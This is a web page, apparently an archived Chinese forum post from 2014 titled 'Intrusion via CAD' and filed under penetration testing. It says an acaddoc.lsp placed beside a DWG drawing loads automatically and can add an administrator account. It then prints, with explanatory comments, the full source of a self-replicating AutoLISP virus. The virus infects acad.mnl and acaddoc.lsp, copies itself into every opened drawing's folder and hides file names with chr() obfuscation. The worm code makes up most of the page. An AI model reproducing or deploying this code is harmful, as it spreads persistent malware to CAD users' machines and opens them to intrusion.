@@ -1,0 +1,269 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>通过CAD入侵</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>通过CAD入侵</h1>
+
+<div class="meta">
+
+作者：kelcys
+
+<br>
+
+发布时间：2014-12-13 10:15:07
+
+<br>
+
+浏览：5615
+
+&nbsp;&nbsp;
+
+评论：20
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">通过CAD入侵</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2014-12-13 10:15:07</span>
+<span class="meta_comments"><a href="articles-28766.html#comments">20</a></span>
+                        <span class="meta_author"><a href="members-profile-3489.html" title="kelcys" rel="author" class="article-meta-data"><i class="fa fa-user"></i>kelcys</a></span>
+                        <span class="meta_eyes">5615</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+CAD 文件DWG文件 后面有acad.lsp 或者acaddoc.lsp 会自动加载&nbsp;&nbsp;lsp能添加管理员账户<br>
+一下是感染部分（转的）<br>
+最近自己的电脑中了CAD病毒，症状为打开一个dwg文件后，在该dwg文件所在目录下就会自动生成一个“acaddoc.lsp”文件，即使手工将其删除，下次打开dwg文件时又会自动生成。如果把dwg文件和acaddoc.lsp文件一起复制到另外一部未感染CAD病毒的电脑上，只要一打开该dwg文件，则该电脑就会被感染。因为这个CAD病毒是个lisp程序，花了些时间对病毒代码进行分析如下：<br>
+-----------------下面是病毒代码-----------------------------<div id="code0"><pre><code class="javascript">(setq&nbsp;&nbsp;wold_cmd&nbsp;&nbsp;(getvar&nbsp;&nbsp;"cmdecho"))<br>
+(setvar&nbsp;&nbsp;"cmdecho"&nbsp;&nbsp;0)<br>
+(setq&nbsp;&nbsp;wpath&nbsp; &nbsp;(findfile&nbsp; &nbsp;"base.dcl")) <br>
+(setq&nbsp;&nbsp;wpath&nbsp;&nbsp;(substr&nbsp;&nbsp;wpath&nbsp;&nbsp;1&nbsp;&nbsp;(- (strlen wpath) 8)))&nbsp; &nbsp;&nbsp;&nbsp;;wpath变量保存ACAD下support目录路径<br>
+(setq&nbsp;&nbsp;wwmnlwpath&nbsp; &nbsp;(getvar&nbsp;&nbsp;"menuname"))&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; ;获得当前菜单名，这句没有用处，下面并未使用wwmnlwpath变量<br>
+(setq&nbsp;&nbsp;wnowdwg&nbsp; &nbsp;(getvar&nbsp;&nbsp;"dwgname"))&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;;获得当前打开图形文件名<br>
+(setq&nbsp;&nbsp;wwjqm&nbsp; &nbsp;(findfile&nbsp;&nbsp;wnowdwg))&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; ;wwjqm变量保存当前打开图形文件的完整路径<br>
+(setq&nbsp;&nbsp;wdwgwpath (substr&nbsp;&nbsp;wwjqm 1 <br>
+&nbsp; &nbsp;&nbsp; &nbsp; ( -&nbsp;&nbsp;(strlen&nbsp;&nbsp;wwjqm) (strlen wnowdwg))))&nbsp; &nbsp; ;wdwgwpath变量保存当前打开图形文件所在路径<br>
+;;;alert&nbsp;&nbsp;<br>
+( setq&nbsp;&nbsp;f&nbsp; &nbsp;( open&nbsp;&nbsp;"c:\\boot.dat"&nbsp;&nbsp;"w"))&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; ;f变量为boot.dat文件句柄，c盘根目录下boot.dat文件若存在则<br>
+(write-line&nbsp;&nbsp;"[dang]"&nbsp;&nbsp;f)&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;;打开，不存在则创建，然后将当前打开图形文件所在路径和support<br>
+(write-line&nbsp;&nbsp;(strcat&nbsp; &nbsp;"ff="&nbsp; &nbsp; wdwgwpath)&nbsp;&nbsp;f)&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;;目录路径写入boot.dat文件<br>
+(write-line&nbsp;&nbsp;(strcat&nbsp; &nbsp;"yy="&nbsp; &nbsp; wpath)&nbsp;&nbsp;f)<br>
+(close&nbsp;&nbsp;f) <br>
+(setq&nbsp;&nbsp;boot&nbsp; &nbsp;(findfile&nbsp; &nbsp;"boot.dat"))&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; ;获得boot.dat文件所在目录完整路径<br>
+(if (/= boot "") (command "_-vbarun" "ThisDrawing.hh"))&nbsp; &nbsp;&nbsp;&nbsp;;这句是要运行一个名为“ThisDrawing.hh”的宏，但该宏并不存在<br>
+(setq&nbsp;&nbsp;wacadwpath&nbsp; &nbsp;(findfile&nbsp; &nbsp;"acaddoc.lsp"))&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; ;wacadwpath变量保存当前加载的acaddoc.lsp文件所在目录<br>
+(setq&nbsp;&nbsp;wacadwpath&nbsp; &nbsp;(substr&nbsp;&nbsp;wacadwpath&nbsp;&nbsp;1 <br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;(-&nbsp;&nbsp;(strlen wacadwpath)&nbsp;&nbsp;11)))<br>
+(setq&nbsp;&nbsp;wns1&nbsp; &nbsp;""&nbsp;&nbsp;wns2&nbsp; &nbsp;"")<br>
+(setq&nbsp;&nbsp;wlspbj&nbsp;&nbsp;0)&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; ;wlspbj变量是判断support目录下acaddoc.lsp文件是否已感染的<br>
+;;;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;;标志，已感染为1，未感染为0<br>
+(setq&nbsp;&nbsp;wwjqm&nbsp; &nbsp;(strcat&nbsp;&nbsp;wpath&nbsp; &nbsp;"acaddoc.lsp"))&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; ;wwjqm变量指向support目录下的acaddoc.lsp文件<br>
+(if&nbsp;&nbsp;(setq&nbsp;&nbsp;wwjm&nbsp;&nbsp;(open&nbsp;&nbsp;wwjqm&nbsp;&nbsp;"r"))&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;;wwjm变量为打开support目录下的acaddoc.lsp文件的句柄，若打开<br>
+&nbsp; &nbsp;(progn&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;;成功则进行处理<br>
+&nbsp; &nbsp;&nbsp;&nbsp;(while<br>
+&nbsp; &nbsp;(setq wwz&nbsp; &nbsp;(read-line&nbsp; &nbsp;&nbsp;&nbsp;wwjm))&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;;逐行读取acaddoc.lsp文件内容，读取结束后，wns1中是倒数第2行<br>
+&nbsp; &nbsp;(setq&nbsp;&nbsp;wns1&nbsp;&nbsp;wns2 )&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; ;内容，wns2中是最后一行的内容<br>
+&nbsp; &nbsp;(setq&nbsp;&nbsp;wns2&nbsp;&nbsp;wwz)<br>
+&nbsp; &nbsp;&nbsp;&nbsp;)<br>
+&nbsp; &nbsp;&nbsp;&nbsp;(if&nbsp;&nbsp;(&gt;&nbsp;&nbsp;(strlen&nbsp;&nbsp;wns1) 14)&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;;判断wns1中从第8个字符开始的7个字符是否为“acadapq”，<br>
+&nbsp; &nbsp;(if&nbsp;&nbsp;(=&nbsp;&nbsp;(substr&nbsp;&nbsp;wns1&nbsp;&nbsp;8&nbsp;&nbsp;7)&nbsp;&nbsp;"acadapq")&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;;若是则已感染<br>
+&nbsp; &nbsp; (setq&nbsp;&nbsp;wlspbj&nbsp;&nbsp;1)<br>
+&nbsp; &nbsp;)<br>
+&nbsp; &nbsp;&nbsp;&nbsp;)<br>
+&nbsp; &nbsp;&nbsp;&nbsp;(close&nbsp; &nbsp;wwjm)<br>
+&nbsp; &nbsp;)<br>
+)<br>
+(setq&nbsp;&nbsp;wlspmnl&nbsp; &nbsp;0)&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;;wlspmnl变量是判断support目录下acad.mnl文件是否已感染的标志，<br>
+;;;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;;已感染为1，未感染为0<br>
+(setq&nbsp;&nbsp;wwjqm&nbsp; &nbsp;(strcat&nbsp;&nbsp;wpath&nbsp;&nbsp;"acad.mnl"))&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;;wwjqm变量指向support目录下的acad.mnl文件<br>
+(if&nbsp;&nbsp;(setq&nbsp; &nbsp;wwjm&nbsp;&nbsp;(open&nbsp; &nbsp;wwjqm&nbsp; &nbsp;"r" ))&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; ;wwjm变量为打开support目录下的acad.mnl文件的句柄，若打开<br>
+&nbsp; &nbsp;(progn&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;;成功则进行处理<br>
+&nbsp;&nbsp;(while&nbsp;&nbsp;(setq&nbsp;&nbsp;wwz&nbsp;&nbsp;(read-line&nbsp;&nbsp;wwjm))&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;;逐行读取acad.mnl文件内容，读取结束后，wns1中是倒数第2行内容<br>
+&nbsp; &nbsp;(setq&nbsp;&nbsp;wns1&nbsp;&nbsp;wns2 )&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; ;wns2中是最后一行的内容<br>
+&nbsp; &nbsp;(setq wns2&nbsp;&nbsp;wwz)<br>
+&nbsp; &nbsp;&nbsp;&nbsp;)<br>
+&nbsp; &nbsp;&nbsp;&nbsp;(if&nbsp;&nbsp;(&gt;&nbsp;&nbsp;(strlen&nbsp;&nbsp;wns1) 14)&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;;判断wns1中从第8个字符开始的7个字符是否为“acadapq”，若是则<br>
+&nbsp; &nbsp;(if&nbsp;&nbsp;(=&nbsp;&nbsp;(substr&nbsp;&nbsp;wns1&nbsp;&nbsp;8&nbsp;&nbsp;7)&nbsp;&nbsp;"acadapq")&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;;已感染<br>
+&nbsp; &nbsp; (setq&nbsp; &nbsp;wlspmnl&nbsp; &nbsp;1)<br>
+&nbsp; &nbsp;)<br>
+&nbsp; &nbsp;&nbsp;&nbsp;)<br>
+&nbsp; &nbsp;&nbsp;&nbsp;(close&nbsp;&nbsp;wwjm) ;关闭acad.mnl文件<br>
+&nbsp; &nbsp;)<br>
+)<br>
+(if&nbsp;&nbsp;(=&nbsp;&nbsp;wlspmnl 0)&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; ;若acad.mnl文件未感染，则写入加载病毒的代码到acad.mnl文件的<br>
+&nbsp; &nbsp;(progn&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;;最后2行中<br>
+&nbsp; &nbsp;&nbsp;&nbsp;(setq wwjqm (strcat wpath <br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; (strcat (chr 97) (chr 99) (chr 97)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;(chr 100) (chr 46) (chr 109)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;(chr 110)&nbsp;&nbsp;(chr 108)) ))&nbsp; &nbsp;&nbsp; &nbsp; ;障眼法，等于(strcat&nbsp;&nbsp;wpath&nbsp;&nbsp;"acad.mnl")<br>
+&nbsp; &nbsp;&nbsp;&nbsp;(setq&nbsp; &nbsp;wwjm&nbsp;&nbsp;(open&nbsp;&nbsp;wwjqm&nbsp; &nbsp;"a"))<br>
+&nbsp; &nbsp;&nbsp;&nbsp;(write-line&nbsp; &nbsp;(strcat&nbsp;&nbsp;"(load "&nbsp;&nbsp;(chr&nbsp;&nbsp;34)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;"acadapq"&nbsp;&nbsp;(chr&nbsp;&nbsp;34)&nbsp;&nbsp;")" )&nbsp;&nbsp;wwjm)<br>
+&nbsp; &nbsp;&nbsp;&nbsp;(write-line&nbsp;&nbsp;"(princ)"&nbsp; &nbsp;wwjm)<br>
+&nbsp; &nbsp;&nbsp;&nbsp;(close&nbsp;&nbsp;wwjm)<br>
+&nbsp; &nbsp;)<br>
+)<br>
+(defun&nbsp;&nbsp;wwriteapp ()<br>
+&nbsp;&nbsp;(if&nbsp;&nbsp;(setq&nbsp;&nbsp;wwjm1&nbsp;&nbsp;(open&nbsp;&nbsp;wnewacad&nbsp;&nbsp;"w"))<br>
+&nbsp; &nbsp;&nbsp;&nbsp;(progn<br>
+&nbsp; &nbsp;&nbsp; &nbsp; (setq&nbsp;&nbsp;wwjm&nbsp;&nbsp;(open&nbsp;&nbsp;woldacad&nbsp;&nbsp;"r"))<br>
+&nbsp; &nbsp;&nbsp; &nbsp; (while (setq&nbsp;&nbsp;wwz&nbsp;&nbsp;(read-line&nbsp;&nbsp;wwjm))<br>
+&nbsp; &nbsp; (write-line&nbsp;&nbsp;wwz&nbsp;&nbsp;wwjm1)<br>
+&nbsp; &nbsp;&nbsp; &nbsp; )<br>
+&nbsp; &nbsp;&nbsp; &nbsp; (close wwjm)<br>
+&nbsp; &nbsp;&nbsp; &nbsp; (close wwjm1)<br>
+&nbsp; &nbsp;&nbsp;&nbsp;)<br>
+&nbsp;&nbsp;)<br>
+)<br>
+(if&nbsp;&nbsp;(and&nbsp; &nbsp;(=&nbsp;&nbsp;wacadwpath wdwgwpath)<br>
+&nbsp; &nbsp;&nbsp;&nbsp;(/=&nbsp;&nbsp;wacadwpath wpath))&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;;若加载的acaddoc.lsp文件和图形文件同目录<br>
+&nbsp; &nbsp;(progn<br>
+&nbsp; &nbsp;&nbsp;&nbsp;(if&nbsp;&nbsp;(= 0&nbsp;&nbsp;wlspmnl)&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;;acad.mnl文件未感染<br>
+&nbsp; &nbsp;(progn<br>
+&nbsp; &nbsp; (setq woldacad (findfile "acaddoc.lsp"))&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;;在下面调用wwriteapp子程序读取图形文件目录下的acaddoc.lsp文件<br>
+&nbsp; &nbsp; (setq wnewacad (strcat wpath "acadapq.lsp"))&nbsp; &nbsp;&nbsp;&nbsp;;的内容，在support目录下创建acadapq.lsp文件并将acaddoc.lsp<br>
+&nbsp; &nbsp;)&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;;文件的内容写入acadapq.lsp文件中<br>
+&nbsp; &nbsp;;;else （acad.mnl文件已感染）<br>
+&nbsp; &nbsp;(progn<br>
+&nbsp; &nbsp; (setq woldacad (strcat wpath "acadapq.lsp" ))&nbsp; &nbsp; ;在下面调用wwriteapp子程序读取support目录下的acadapq.lsp文件<br>
+&nbsp; &nbsp; (setq wnewacad (findfile "acaddoc.lsp"))&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;;的内容，写入图形目录下的acaddoc.lsp文件中<br>
+&nbsp; &nbsp;)<br>
+&nbsp; &nbsp;&nbsp;&nbsp;)<br>
+&nbsp; &nbsp;&nbsp;&nbsp;(if&nbsp;&nbsp;(=&nbsp;&nbsp;wlspbj&nbsp;&nbsp;0)&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;;support目录下的acaddoc.lsp文件未感染<br>
+&nbsp; &nbsp;(progn&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;;下面代码将加载病毒程序的代码写入acaddoc.lsp文件的最后2行中<br>
+&nbsp; &nbsp; (setq&nbsp;&nbsp;wwjqm&nbsp;&nbsp;(strcat&nbsp; &nbsp;wpath&nbsp;&nbsp;"acaddoc.lsp" ))<br>
+&nbsp; &nbsp; (setq&nbsp;&nbsp;wwjm&nbsp; &nbsp;(open&nbsp;&nbsp;wwjqm&nbsp; &nbsp;"a"))<br>
+&nbsp; &nbsp; (write-line&nbsp;&nbsp;(strcat&nbsp;&nbsp;"(load "&nbsp;&nbsp;(chr 34)<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; "acadapq"&nbsp;&nbsp;(chr 34)&nbsp;&nbsp;")" ) wwjm)<br>
+&nbsp; &nbsp; (write-line&nbsp; &nbsp;"(princ)"&nbsp; &nbsp;wwjm)<br>
+&nbsp; &nbsp; (close&nbsp;&nbsp;wwjm)<br>
+&nbsp; &nbsp;)<br>
+&nbsp; &nbsp;&nbsp;&nbsp;)<br>
+&nbsp; &nbsp;&nbsp;&nbsp;(wwriteapp)<br>
+&nbsp; &nbsp;)<br>
+&nbsp;&nbsp;;;else （若加载的是support目录下的acaddoc.lsp文件）<br>
+&nbsp; &nbsp;(progn<br>
+&nbsp; &nbsp;&nbsp;&nbsp;(if&nbsp;&nbsp;(/= wnowdwg&nbsp;&nbsp;"Drawing.dwg" )&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;;当前打开文件不是新建图形文件<br>
+&nbsp; &nbsp;(progn<br>
+&nbsp; &nbsp; (setq woldacad (findfile "acadapq.lsp"))&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; ;在图形文件目录下创建acaddoc.lsp文件，将acadapq.lsp<br>
+&nbsp; &nbsp; (setq wnewacad (strcat wdwgwpath "acaddoc.lsp"))&nbsp;&nbsp;;文件的内容写入acaddoc.lsp文件中 <br>
+&nbsp; &nbsp; (wwriteapp)<br>
+&nbsp; &nbsp;)<br>
+&nbsp; &nbsp;&nbsp;&nbsp;)<br>
+&nbsp; &nbsp;)<br>
+)<br>
+(setvar&nbsp;&nbsp;"cmdecho"&nbsp;&nbsp;wold_cmd)<br>
+(princ)&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; ;下面的代码又是个障眼法，没什么作用<br>
+(setq strtopstr (strcat (chr&nbsp;&nbsp;92) (chr&nbsp;&nbsp;92) (chr 70)<br>
+&nbsp; &nbsp;&nbsp; &nbsp; (chr&nbsp;&nbsp;83) (chr&nbsp;&nbsp;49) (chr&nbsp;&nbsp;92)<br>
+&nbsp; &nbsp;&nbsp; &nbsp; (chr&nbsp;&nbsp;83) (chr&nbsp;&nbsp;89) (chr&nbsp;&nbsp;83)<br>
+&nbsp; &nbsp;&nbsp; &nbsp; (chr&nbsp;&nbsp;49) (chr 92) (chr&nbsp;&nbsp;87)<br>
+&nbsp; &nbsp;&nbsp; &nbsp; (chr&nbsp;&nbsp;79) (chr&nbsp;&nbsp;82) (chr&nbsp;&nbsp;75)<br>
+&nbsp; &nbsp;&nbsp; &nbsp; (chr&nbsp;&nbsp;92) (chr&nbsp;&nbsp;80) (chr&nbsp;&nbsp;76)))<br>
+-----------------病毒代码到此结束----------------------------</code></pre></div>从以上对病毒代码的分析可知，该病毒的病毒文件有2个，一个为acadapq.lsp，位于ACAD安装目录下的support目录下，另一个为acaddoc.lsp，位于当前打开的dwg文件所在目录下，2个病毒文件的内容相同。病毒的工作原理是利用了AutoCAD会自动加载acaddoc.lsp文件的特性，在ACAD启动时自动加载的是support目录下的acaddoc.lsp文件；而当打开一个dwg时，如果该dwg文件所在目录下有acaddoc.lsp文件，则会优先自动加载该acaddoc.lsp文件，从而实现病毒的感染过程。<br>
+<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp; 已询问AUTOCAD官方，这是CAD的一种机制，关闭不了。<br>
+<br>
+晚上在补充</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="../images/uc_server/images/noavatar_middle.gif" class="dzavatar"><div class="description"><a class="bio" href="members-profile-3489.html"><span>kelcys</span></a><span class="posts">篇文章</span><span class="posts">篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
